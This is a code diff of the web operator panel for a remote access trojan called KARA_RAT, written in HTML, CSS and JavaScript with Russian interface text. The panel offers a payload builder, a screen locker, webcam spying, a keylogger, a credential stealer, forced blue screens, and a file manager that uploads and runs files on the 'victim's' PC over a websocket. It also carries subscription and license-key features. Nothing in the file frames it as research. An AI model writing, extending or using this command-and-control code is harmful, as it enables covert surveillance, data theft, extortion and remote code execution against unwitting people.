@@ -27,13 +27,7 @@ body{
   background:#000 url('windaxp.jpg') center center / cover no-repeat fixed;
   display:flex;flex-direction:column;overflow:hidden;user-select:none;
 }
-
-/* ===== TOP BAR ===== */
-.topbar{
-  height:32px;background:rgba(17,22,31,0.95);border-bottom:1px solid var(--border);
-  display:flex;align-items:center;padding:0 10px;gap:15px;flex-shrink:0;
-  backdrop-filter: blur(10px);z-index:100;
-}
+.topbar{height:32px;background:rgba(17,22,31,0.95);border-bottom:1px solid var(--border);display:flex;align-items:center;padding:0 10px;gap:15px;flex-shrink:0;backdrop-filter: blur(10px);z-index:100;}
 .logo{font-weight:bold;font-size:14px;color:#fff;letter-spacing:1px;}
 .logo span{color:var(--accent)}
 .nav-links{display:flex;gap:15px;}
@@ -44,14 +38,9 @@ body{
 .btn-sm:hover{border-color:var(--accent);color:var(--accent);}
 .btn-sm.active{border-color:var(--accent);color:var(--accent);background:rgba(74,158,255,0.1);}
 .top-dropdown{background:var(--panel-2);border:1px solid var(--border);color:var(--text);padding:2px 5px;border-radius:3px;font-size:11px;font-family:var(--font);outline:none;}
-.top-dropdown:focus{border-color:var(--accent);}
 .stats{color:var(--red);font-weight:bold;font-size:11px;display:flex;gap:10px;align-items:center;}
 .fps-counter { color: var(--green); font-weight: bold; margin-left: 10px; font-size: 11px; }
-
-/* ===== MAIN CONTAINER ===== */
 .main-container{flex:1;display:flex;overflow:hidden;background:rgba(10,14,23,0.85);backdrop-filter: blur(4px);}
-
-/* ===== SIDEBAR LEFT ===== */
 .sidebar-left{width:180px;background:rgba(17,22,31,0.95);border-right:1px solid var(--border);display:flex;flex-direction:column;flex-shrink:0;overflow-y:auto;}
 .sidebar-title{font-size:10px;color:var(--text-muted);padding:15px 15px 5px 15px;text-transform:uppercase;letter-spacing:1px;}
 .side-item{display:flex;justify-content:space-between;align-items:center;padding:8px 15px;cursor:pointer;color:var(--text-muted);transition:0.1s;border-left:2px solid transparent;}
@@ -59,23 +48,17 @@ body{
 .side-item.active{color:#fff;background:rgba(74,158,255,0.1);border-left-color:var(--accent);}
 .side-item .count{font-size:10px;color:var(--text-muted);}
 .sidebar-footer{margin-top:auto;border-top:1px solid var(--border);padding:10px 15px;font-size:10px;color:var(--text-muted);line-height:1.6;}
-
-/* ===== CENTER AREA ===== */
 .center-area{flex:1;display:flex;flex-direction:column;min-width:0;}
 .center-toolbar{height:32px;background:rgba(17,22,31,0.95);border-bottom:1px solid var(--border);display:flex;align-items:center;padding:0 10px;gap:5px;flex-shrink:0;flex-wrap:wrap;}
 .viewer{flex:1;position:relative;display:flex;align-items:center;justify-content:center;background:rgba(0,0,0,0.4);margin:15px;border:1px solid var(--border);overflow:hidden;}
 .viewer img{max-width:100%;max-height:100%;object-fit:contain;}
 .no-signal{text-align:center;font-family:var(--font-mono);color:#555;font-size:12px;line-height:1.8;letter-spacing:1px;}
-
-/* ===== SIDEBAR RIGHT ===== */
 .sidebar-right{width:280px;background:rgba(17,22,31,0.95);border-left:1px solid var(--border);display:flex;flex-direction:column;flex-shrink:0;}
 .right-header{height:24px;background:var(--panel-2);border-bottom:1px solid var(--border);display:flex;justify-content:space-between;align-items:center;padding:0 10px;font-size:11px;color:var(--accent);}
 .search-box{padding:10px;}
 .search-box input{width:100%;background:#000;border:1px solid var(--border);color:var(--text);padding:5px 8px;font-family:var(--font);font-size:11px;outline:none;}
 .search-box input:focus{border-color:var(--accent);}
 .right-footer{margin-top:auto;border-top:1px solid var(--border);padding:10px;font-size:10px;color:var(--text-muted);line-height:1.6;}
-
-/* ===== WINDOWS ===== */
 .win{position:fixed;top:60px;left:120px;min-width:320px;min-height:160px;background:var(--panel);border:1px solid var(--border);border-radius:4px;box-shadow:0 4px 20px rgba(0,0,0,0.8);display:flex;flex-direction:column;z-index:10;}
 .win.maximized{top:30px!important;left:0!important;width:100%!important;height:calc(100% - 30px)!important;border-radius:0;z-index:9999;}
 .win.minimized{display:none;}
@@ -87,8 +70,6 @@ body{
 .tb-x:hover{background:var(--red);color:#fff;}
 .win-body{flex:1;display:flex;overflow:auto;background:var(--panel);gap:6px;padding:10px;min-height:0;flex-direction:column;}
 .statusbar{height:24px;background:var(--panel-2);border-top:1px solid var(--border);display:flex;align-items:center;padding:0 10px;font-size:10px;color:var(--text-muted);flex-shrink:0;gap:10px;}
-
-/* Resize handles */
 .rz{position:absolute;z-index:20;}
 .rz-e{top:6px;right:-3px;width:6px;height:calc(100% - 12px);cursor:e-resize;}
 .rz-s{bottom:-3px;left:6px;width:calc(100% - 12px);height:6px;cursor:s-resize;}
@@ -98,8 +79,6 @@ body{
 .rz-sw{bottom:-3px;left:-3px;width:14px;height:14px;cursor:sw-resize;}
 .rz-ne{top:-3px;right:-3px;width:14px;height:14px;cursor:ne-resize;}
 .rz-nw{top:-3px;left:-3px;width:14px;height:14px;cursor:nw-resize;}
-
-/* Inputs */
 .toolbar{display:flex;align-items:center;gap:6px;padding:6px;background:var(--panel-2);border-bottom:1px solid var(--border);flex-shrink:0;flex-wrap:wrap;}
 .xp-btn{background:var(--panel-2);border:1px solid var(--border);border-radius:3px;padding:4px 12px;font-family:var(--font);font-size:11px;cursor:pointer;color:var(--text);transition:0.1s;}
 .xp-btn:hover{border-color:var(--accent);color:var(--accent);}
@@ -107,15 +86,11 @@ body{
 .xp-primary{background:rgba(74,158,255,0.1);border-color:var(--accent);color:var(--accent);}
 .xp-inp{border:1px solid var(--border);padding:5px 8px;font-family:var(--font);font-size:11px;width:100%;margin-bottom:5px;background:#000;color:var(--text);border-radius:3px;}
 .xp-inp:focus{outline:1px solid var(--accent);}
-
-/* Tables */
 .listbox-wrap{flex:1;overflow:auto;background:#000;border:1px solid var(--border);margin:6px;border-radius:3px;min-height:0;}
 .xp-table{width:100%;border-collapse:collapse;font-size:11px;background:#000;}
 .xp-table th{background:var(--panel-2);border-bottom:1px solid var(--border);padding:6px 8px;text-align:left;font-weight:normal;color:var(--accent);position:sticky;top:0;}
 .xp-table td{padding:6px 8px;border-bottom:1px solid #1a202c;}
 .xp-table tr:hover{background:rgba(255,255,255,0.05);}
-
-/* Fieldsets / builder */
 fieldset{border:1px solid var(--border);padding:10px;margin-bottom:10px;background:var(--panel-2);border-radius:3px;}
 legend{padding:0 5px;font-weight:bold;color:var(--accent);font-size:11px;}
 fieldset label{display:flex;align-items:center;gap:8px;margin-bottom:8px;font-size:11px;color:var(--text-muted);flex-wrap:wrap;}
@@ -127,15 +102,11 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
 .instructions{background:#000;border:1px solid var(--border);padding:10px;margin:10px;font-size:11px;line-height:1.6;color:var(--text-muted);border-radius:3px;}
 .instructions h4{color:var(--accent);margin-bottom:5px;}
 .instructions pre,.instructions code{background:var(--panel-2);padding:8px;border:1px solid var(--border);font-family:var(--font-mono);font-size:11px;display:block;margin:5px 0;white-space:pre-wrap;word-break:break-all;user-select:all;color:var(--text);}
-
-/* Modals */
 .xp-modal{position:fixed;inset:0;background:rgba(0,0,0,0.7);z-index:5000;display:flex;align-items:center;justify-content:center;backdrop-filter:blur(3px);}
 .xp-dialog{background:var(--panel);border:1px solid var(--border);border-radius:4px;min-width:300px;max-width:90vw;box-shadow:0 10px 30px rgba(0,0,0,0.9);display:flex;flex-direction:column;}
 .xp-dialog-body{padding:15px;}
 .xp-dialog-foot{padding:10px;display:flex;gap:10px;justify-content:flex-end;border-top:1px solid var(--border);}
 .xp-dialog .titlebar{cursor:default;background:var(--panel-2);}
-
-/* Effects layout */
 .effects-wrap { display: flex; flex-direction: column; gap: 8px; flex:1; overflow-y: auto; padding: 10px; max-height: calc(100vh - 150px); }
 .effect-card { border: 1px solid var(--border); padding: 8px; background: #11161f; border-radius: 3px; flex-shrink: 0; }
 .effect-title { color: var(--accent); font-weight: bold; margin-bottom: 3px; font-size: 11px; }
@@ -145,17 +116,8 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
 .effect-card button:hover { background: #2a3442; border-color: var(--accent); }
 .effect-card button.danger { color: var(--red); border-color: var(--red); }
 .effect-card button.danger:hover { background: rgba(208,74,74,0.1); }
-
-/* Warning block */
 .warning-block { background: rgba(208,74,74,0.1); border: 1px solid var(--red); color: var(--red); padding: 15px; text-align: center; border-radius: 4px; margin: 20px; font-weight: bold; font-size: 14px; }
-
-/* Log panels */
-.log-panel {
-  background:#000; border:1px solid var(--border); padding:10px;
-  font-family:var(--font-mono); font-size:11px; color:var(--green);
-  overflow-y:auto; white-space:pre-wrap; word-break:break-all;
-}
-
+.log-panel { background:#000; border:1px solid var(--border); padding:10px; font-family:var(--font-mono); font-size:11px; color:var(--green); overflow-y:auto; white-space:pre-wrap; word-break:break-all; }
 @media(max-width:768px){
   .sidebar-left,.sidebar-right{display:none;}
   .win{top:40px!important;left:0!important;width:100%!important;height:calc(100% - 40px)!important;border-radius:0;}
@@ -164,7 +126,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
 </head>
 <body>
 
-<!-- TOP BAR -->
 <div class="topbar">
   <div class="logo">KARA<span>_RAT</span></div>
   <div class="nav-links">
@@ -185,10 +146,7 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- MAIN LAYOUT -->
 <div class="main-container">
-
-  <!-- LEFT SIDEBAR -->
   <div class="sidebar-left">
     <div class="sidebar-title">пульт</div>
     <div class="side-item active" onclick="openWindow('users'); setSideActive(this)">
@@ -213,7 +171,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
     </div>
   </div>
 
-  <!-- CENTER VIEWER -->
   <div class="center-area">
     <div class="center-toolbar">
       <button class="btn-sm active" id="btn-admin" onclick="toggleBtn(this, 'admin')">управление вкл</button>
@@ -235,7 +192,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
     </div>
   </div>
 
-  <!-- RIGHT SIDEBAR -->
   <div class="sidebar-right">
     <div class="right-header">
       <span>юзеры</span>
@@ -252,9 +208,8 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- WEBCAM WINDOW -->
 <div class="win" id="win-cam" style="display:none; width: 640px; height: 480px;">
-  <div class="titlebar"><span class="t-text">Веб-камера</span>
+  <div class="titlebar"><span class="t-text" id="camTarget">Веб-камера</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
   </div>
   <div class="win-body" style="padding:0; overflow:hidden; position:relative; background:#000;">
@@ -263,7 +218,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- USERS WINDOW -->
 <div class="win" id="win-users" style="display:none;">
   <div class="titlebar"><span class="t-text">User list</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -283,7 +237,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
-<!-- BUILDER WINDOW -->
 <div class="win" id="win-build" style="display:none;">
   <div class="titlebar"><span class="t-text">Builder</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -325,7 +278,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
-<!-- LOCKER WINDOW -->
 <div class="win" id="win-locker" style="display:none;">
   <div class="titlebar"><span class="t-text">Винлокер (KARA_LOCK)</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -358,7 +310,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
-<!-- FORUM WINDOW -->
 <div class="win" id="win-forum" style="display:none;">
   <div class="titlebar"><span class="t-text">Forum / Info</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -377,7 +328,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
-<!-- KEYS WINDOW -->
 <div class="win" id="win-keys" style="display:none;">
   <div class="titlebar"><span class="t-text">Licenses</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -400,7 +350,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
-<!-- PROFILE WINDOW -->
 <div class="win" id="win-profile" style="display:none;">
   <div class="titlebar"><span class="t-text">Settings</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -432,7 +381,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
-<!-- ADMIN PANEL -->
 <div class="win" id="win-admin_panel" style="display:none;">
   <div class="titlebar"><span class="t-text">Admin Panel</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -444,7 +392,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
-<!-- SUBSCRIPTIONS WINDOW -->
 <div class="win" id="win-subs" style="display:none;">
   <div class="titlebar"><span class="t-text">Subscriptions</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -467,7 +414,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   <div class="rz rz-n"></div><div class="rz rz-s"></div><div class="rz rz-e"></div><div class="rz rz-w"></div><div class="rz rz-ne"></div><div class="rz rz-nw"></div><div class="rz rz-se"></div><div class="rz rz-sw"></div>
 </div>
 
-<!-- EFFECTS WINDOW -->
 <div class="win" id="win-effects" style="display:none;">
   <div class="titlebar"><span class="t-text">Эффекты</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -481,7 +427,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
         <select id="bsod_time"><option>5</option><option>10</option><option>15</option></select>
         <button class="xp-btn danger" onclick="sendCmd('bsod ' + document.getElementById('bsod_time').value)">Вызвать BSOD</button>
       </div>
-
       <div class="effect-card">
         <div class="effect-title">Тряска окон</div>
         <div class="effect-desc">Реально трясет активное окно.</div>
@@ -489,7 +434,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
         <select id="shake_time"><option>5</option><option>10</option></select>
         <button class="xp-btn" onclick="sendCmd('effect_shake ' + document.getElementById('shake_time').value)">Трясти</button>
       </div>
-
       <div class="effect-card">
         <div class="effect-title">Инверсия цветов</div>
         <div class="effect-desc">Инвертирует цвета на экране.</div>
@@ -497,7 +441,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
         <select id="invert_time"><option>5</option><option>10</option></select>
         <button class="xp-btn" onclick="sendCmd('effect_invert ' + document.getElementById('invert_time').value)">Глюкануть</button>
       </div>
-
       <div class="effect-card">
         <div class="effect-title">Выключить монитор</div>
         <div class="effect-desc">Гасит экран на время.</div>
@@ -509,7 +452,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- PROTECT WINDOW -->
 <div class="win" id="win-protect" style="display:none;">
   <div class="titlebar"><span class="t-text">Защита</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -538,7 +480,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- COMP WINDOW -->
 <div class="win" id="win-comp" style="display:none;">
   <div class="titlebar"><span class="t-text">Компьютер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -571,7 +512,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- KEYLOGGER WINDOW -->
 <div class="win" id="win-keylogger" style="display:none;">
   <div class="titlebar"><span class="t-text">Кейлоггер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -591,7 +531,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- STEALER WINDOW -->
 <div class="win" id="win-stealer" style="display:none;">
   <div class="titlebar"><span class="t-text">Стиллер</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -610,7 +549,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- FILES WINDOW -->
 <div class="win" id="win-files" style="display:none;">
   <div class="titlebar"><span class="t-text">Файлы</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -619,18 +557,15 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
     <fieldset>
       <legend>Файловый менеджер</legend>
       <p class="effect-desc">Загружает файл с твоего ПК на ПК жертвы и запускает его.</p>
-
       <div style="display:flex; gap:5px; margin-bottom:10px; align-items:center;">
         <input type="file" id="fileUpload" style="display:none;" onchange="uploadAndRun()">
         <button class="xp-btn xp-primary" style="flex:1" onclick="document.getElementById('fileUpload').click()">Выбрать файл и запустить</button>
       </div>
-
       <div class="log-panel" style="height:300px;" id="fileLog">&gt; Ожидание файла...</div>
     </fieldset>
   </div>
 </div>
 
-<!-- PRANKS WINDOW -->
 <div class="win" id="win-pranks" style="display:none;">
   <div class="titlebar"><span class="t-text">Приколы</span>
     <div class="t-btns"><button class="tb" data-min>_</button><button class="tb" data-max>□</button><button class="tb tb-x" data-close>×</button></div>
@@ -645,7 +580,6 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
   </div>
 </div>
 
-<!-- Modals -->
 <div id="accountsModal" class="xp-modal" style="display:none;"><div class="xp-dialog">
   <div class="titlebar"><span class="t-text">Accounts</span><div class="t-btns"><button class="tb tb-x" onclick="closeAccountsModal()">×</button></div></div>
   <div class="xp-dialog-body"><div id="accUsername">-</div></div>
@@ -662,24 +596,15 @@ fieldset label input:focus,fieldset label select:focus{border-color:var(--accent
 </div></div>
 
 <script>
-/* ============================================================
-   KARA_RAT control
-   ============================================================ */
-
-/* ---------- helpers ---------- */
 function $(id){ return document.getElementById(id); }
 function setText(id, v){ var el = $(id); if (el) el.innerText = v; }
 function showBlock(id){ var el = $(id); if (el) el.style.display = 'block'; }
 function showFlex(id){ var el = $(id); if (el) el.style.display = 'flex'; }
-function escapeHtml(s){
-  return String(s == null ? '' : s).replace(/[&<>"']/g, function(m){
-    return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[m];
-  });
-}
+function escapeHtml(s){ return String(s == null ? '' : s).replace(/[&<>"']/g, function(m){ return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[m]; }); }
 function appendLog(id, text){
   var el = $(id); if (!el) return;
   var cur = el.innerText;
-  if (cur === '> Ожидание...' || cur === '> Лог клавиш...' || cur === '> Нажми кнопку ниже...' || cur === '> Ожидание файла...' || cur === '> Лог очищен...') {
+  if (cur === '> Ожидание...' || cur === '> Лог клавиш...' || cur === '> Нажми кнопку ниже...' || cur === '> Ожидание файла...' || cur === '> Лог очищен...' || cur === '> Очищено...' || cur === '> Сбор данных...') {
     el.innerText = text;
   } else {
     el.innerText = cur + '\n' + text;
@@ -687,7 +612,6 @@ function appendLog(id, text){
   el.scrollTop = el.scrollHeight;
 }
 
-// Подсчет функций в окнах для сайдбара
 function updateCounts(){
   var effectsCount = document.querySelectorAll('#win-effects .effect-card').length;
   var compCount = document.querySelectorAll('#win-comp .xp-btn').length;
@@ -696,7 +620,6 @@ function updateCounts(){
   var stealerCount = document.querySelectorAll('#win-stealer .xp-btn').length;
   var keyloggerCount = document.querySelectorAll('#win-keylogger .xp-btn').length;
   var pranksCount = document.querySelectorAll('#win-pranks .effect-card').length;
-
   setText('count-effects', effectsCount);
   setText('count-comp', compCount);
   setText('count-protect', protectCount);
@@ -706,7 +629,6 @@ function updateCounts(){
   setText('count-pranks', pranksCount > 0 ? pranksCount : '?');
 }
 
-/* ---------- state ---------- */
 var ws = null;
 var currentClient = null;
 var meUsername = 'local';
@@ -726,12 +648,8 @@ var frameCount = 0;
 var currentFps = 0;
 var selectedProcPid = null;
 
-function isOnline(c){
-  return c.online === true || c.online === 1 || c.online === '1' ||
-         c.online === 'true' || c.online === undefined;
-}
+function isOnline(c){ return c.online === true || c.online === 1 || c.online === '1' || c.online === 'true' || c.online === undefined; }
 
-/* ---------- window manager ---------- */
 function bringToFront(win){ win.style.zIndex = ++zTop; }
 
 window.openWindow = function(name){
@@ -752,15 +670,12 @@ window.openWindow = function(name){
   if (name === 'keylogger') setText('kl_target', currentClient || 'не выбран');
   if (name === 'comp') setText('comp_target', currentClient || 'не выбран');
 };
-window.closeWindow = function(name){
-  var win = $('win-' + name); if (win) win.style.display = 'none';
-};
+window.closeWindow = function(name){ var win = $('win-' + name); if (win) win.style.display = 'none'; };
 window.setSideActive = function(el){
   document.querySelectorAll('.sidebar-left .side-item').forEach(function(i){ i.classList.remove('active'); });
   if (el) el.classList.add('active');
 };
 
-/* ---------- drag & resize ---------- */
 var dragWin = null, dragX = 0, dragY = 0;
 document.addEventListener('mousedown', function(e){
   var tb = e.target.closest('.titlebar');
@@ -816,7 +731,6 @@ function endResize(){
   document.removeEventListener('mouseup', endResize);
 }
 
-/* ---------- bind window controls ---------- */
 document.querySelectorAll('.win').forEach(function(win){
   var name = win.id.replace('win-', '');
   win.addEventListener('mousedown', function(){ bringToFront(win); });
@@ -829,7 +743,6 @@ document.querySelectorAll('.win').forEach(function(win){
   if (x) x.onclick = function(e){ e.stopPropagation(); win.classList.toggle('maximized'); };
 });
 
-/* ---------- toggle logic ---------- */
 window.toggleBtn = function(btn, cmdKey){
   if (!requireClient()) return;
   var isActive = btn.classList.contains('active');
@@ -860,34 +773,23 @@ window.toggleEffect = function(btn, cmdKey){
   }
 };
 
-/* ---------- file upload ---------- */
 window.uploadAndRun = function() {
   var fileInput = $('fileUpload');
   if (!fileInput || !fileInput.files.length) return;
   var file = fileInput.files[0];
   if (!requireClient()) return;
-
   appendLog('fileLog', '> Загрузка: ' + file.name + ' (' + (file.size/1024).toFixed(1) + ' KB)...');
-
   var reader = new FileReader();
   reader.onload = function(e) {
     var b64 = e.target.result.split(',')[1];
-    var payload = {
-      action: 'command',
-      client_id: currentClient,
-      cmd: 'run_file_b64 ' + file.name + '|||' + b64
-    };
-    if (wsSend(payload)) {
-      appendLog('fileLog', '> Файл отправлен, клиент скачивает...');
-    } else {
-      appendLog('fileLog', '> ОШИБКА: нет соединения с сервером!');
-    }
+    var payload = { action: 'command', client_id: currentClient, cmd: 'run_file_b64 ' + file.name + '|||' + b64 };
+    if (wsSend(payload)) { appendLog('fileLog', '> Файл отправлен, клиент скачивает...'); }
+    else { appendLog('fileLog', '> ОШИБКА: нет соединения с сервером!'); }
   };
   reader.readAsDataURL(file);
   fileInput.value = '';
 };
 
-/* ---------- procs ---------- */
 window.killProc = function() {
   if (!selectedProcPid) { alert('Выбери процесс в таблице!'); return; }
   sendCmd('kill_proc ' + selectedProcPid);
@@ -897,10 +799,7 @@ function renderProcs(procs) {
   var tbody = $('procBody');
   if (!tbody) return;
   tbody.innerHTML = '';
-  if (!procs || !procs.length) {
-    tbody.innerHTML = '<tr><td colspan="2" style="color:#555;text-align:center;">пусто</td></tr>';
-    return;
-  }
+  if (!procs || !procs.length) { tbody.innerHTML = '<tr><td colspan="2" style="color:#555;text-align:center;">пусто</td></tr>'; return; }
   procs.forEach(function(p) {
     var tr = document.createElement('tr');
     tr.style.cursor = 'pointer';
@@ -914,46 +813,30 @@ function renderProcs(procs) {
   });
 }
 
-/* ---------- stealer / keylogger log controls ---------- */
 window.startStealer = function(){
   if (!requireClient()) return;
   var sl = $('stealerLog'); if (sl) sl.innerText = '> Сбор данных...';
   sendCmd('steal_start');
 };
-window.clearStealerLog = function() {
-  var log = $('stealerLog');
-  if (log) log.innerText = '> Очищено...';
-};
+window.clearStealerLog = function() { var log = $('stealerLog'); if (log) log.innerText = '> Очищено...'; };
 window.downloadReport = function() {
-  var log = $('stealerLog');
-  if (!log) return;
-  var text = log.innerText;
-  var blob = new Blob([text], {type: 'text/plain'});
+  var log = $('stealerLog'); if (!log) return;
+  var blob = new Blob([log.innerText], {type: 'text/plain'});
   var url = URL.createObjectURL(blob);
-  var a = document.createElement('a');
-  a.href = url;
-  a.download = 'stealer_report_' + Date.now() + '.txt';
-  document.body.appendChild(a);
-  a.click();
-  a.remove();
+  var a = document.createElement('a'); a.href = url; a.download = 'stealer_report_' + Date.now() + '.txt';
+  document.body.appendChild(a); a.click(); a.remove();
   setTimeout(function(){ URL.revokeObjectURL(url); }, 1000);
 };
-window.clearKlLog = function(){
-  var kl = $('klLog'); if (kl) kl.innerText = '> Лог очищен...';
-  sendCmd('kl_clear');
-};
+window.clearKlLog = function(){ var kl = $('klLog'); if (kl) kl.innerText = '> Лог очищен...'; sendCmd('kl_clear'); };
 window.downloadKlLog = function(){
-  var kl = $('klLog');
-  if (!kl) return;
+  var kl = $('klLog'); if (!kl) return;
   var blob = new Blob([kl.innerText], {type:'text/plain'});
   var url = URL.createObjectURL(blob);
-  var a = document.createElement('a');
-  a.href = url; a.download = 'keylog_' + Date.now() + '.txt';
+  var a = document.createElement('a'); a.href = url; a.download = 'keylog_' + Date.now() + '.txt';
   document.body.appendChild(a); a.click(); a.remove();
   setTimeout(function(){ URL.revokeObjectURL(url); }, 1000);
 };
 
-/* ---------- theme ---------- */
 window.updateGradientPreview = function(){
   var c1 = ($('gradColor1') || {}).value || '#4a9eff';
   var c2 = ($('gradColor2') || {}).value || '#0a0e17';
@@ -981,91 +864,53 @@ window.clearBgImage = function(){
 };
 window.saveTheme = function(){
   var accent = ($('settingAccent') || {}).value;
-  var bg = ($('settingBg') || {}).value;
   if (accent) { document.documentElement.style.setProperty('--accent', accent); try { localStorage.setItem('kara_accent', accent); } catch(e){} }
-  if (bg) { try { localStorage.setItem('kara_bg', bg); } catch(e){} }
   alert('Theme saved!');
 };
 window.resetTheme = function(){
-  ['kara_accent','kara_bg','kara_grad_c1','kara_grad_c2','kara_grad_angle','kara_custom_bg']
-    .forEach(function(k){ try { localStorage.removeItem(k); } catch(e){} });
+  ['kara_accent','kara_bg','kara_grad_c1','kara_grad_c2','kara_grad_angle','kara_custom_bg'].forEach(function(k){ try { localStorage.removeItem(k); } catch(e){} });
   location.reload();
 };
 
-/* ---------- auth ---------- */
 function initAuth(){
   fetch('/me', { cache:'no-store' })
-    .then(function(r){
-      if (!r.ok) throw new Error('me_failed');
-      return r.json();
-    })
+    .then(function(r){ if (!r.ok) throw new Error('me_failed'); return r.json(); })
     .then(function(me){
       meUsername = me.username || '?';
       meRole = me.role || 'user';
       meSub = me.expires_at || null;
-
-      setText('pUsername', meUsername);
-      setText('pRole', meRole);
-      setText('forumUsername', meUsername);
+      setText('pUsername', meUsername); setText('pRole', meRole); setText('forumUsername', meUsername);
       setText('accUsername', meUsername + (meRole === 'admin' ? ' (Admin)' : ''));
       setText('headerUsername', meUsername);
-
       var subText = 'Нет';
-      if (meSub) {
-        var expDate = new Date(meSub);
-        if (expDate > new Date()) subText = expDate.toLocaleDateString();
-        else subText = 'Истекла (' + expDate.toLocaleDateString() + ')';
-      }
+      if (meSub) { var expDate = new Date(meSub); if (expDate > new Date()) subText = expDate.toLocaleDateString(); else subText = 'Истекла (' + expDate.toLocaleDateString() + ')'; }
       setText('pSub', subText);
-
       if (meRole !== 'admin' && (!meSub || new Date(meSub) < new Date())) {
         var container = document.querySelector('.main-container');
-        var warning = document.createElement('div');
-        warning.className = 'warning-block';
+        var warning = document.createElement('div'); warning.className = 'warning-block';
         warning.innerHTML = 'У вас нет активной подписки!<br>Пожалуйста, активируйте ключ в разделе профиля.';
-        container.style.display = 'none';
-        document.body.appendChild(warning);
-      } else {
